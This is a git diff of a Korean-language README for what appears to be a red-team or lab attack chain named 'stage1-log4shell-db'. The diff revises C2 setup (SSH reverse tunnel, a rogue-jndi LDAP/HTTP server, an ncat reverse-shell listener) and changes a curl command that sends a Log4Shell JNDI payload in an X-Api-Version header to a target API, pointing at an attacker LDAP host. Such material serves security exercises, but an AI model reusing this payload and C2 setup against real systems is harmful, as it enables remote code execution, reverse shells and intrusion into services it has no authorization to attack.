@@ -15,11 +15,14 @@
 cp common/targets.env.example common/targets.env
 vi common/targets.env   # Kali IP, C2 키 등 채우기
 
-# C2 인프라 기동 (tmux 4개 창: tunnel, ldap, http, listener)
+# C2 인프라 기동 (tmux 3개 창: tunnel, jndi, listener)
 bash stage1-log4shell-db/01-ssh-tunnel-and-servers.sh
 ```
 
-기동 후 `tmux attach -t stage1`으로 4개 창 모두 대기 중인지 확인.
+기동 후 `tmux attach -t stage1`으로 3개 창 모두 대기 중인지 확인.
+- **tunnel**: SSH 리버스 터널 (C2 EC2 경유)
+- **jndi**: rogue-jndi (LDAP + HTTP 통합 서버)
+- **listener**: ncat 리버스셸 대기
 
 ---
 
@@ -61,7 +64,7 @@ curl -sk -o /dev/null -w "HTTP %{http_code}  %{time_total}s\n" \
 ```bash
 # A1-02: JNDI 페이로드 전송 (X-Api-Version 헤더)
 curl -sk -o /dev/null -w "HTTP %{http_code}  %{time_total}s\n" \
-  -H 'X-Api-Version: ${jndi:ldap://10.30.10.20:1389/ReverseShell}' \
+  -H 'X-Api-Version: ${jndi:ldap://10.30.10.20:1389/o=reference}' \
   "https://skylogis.co/api/shipments?trackingNo=SL-202612-000001"
 ```
 
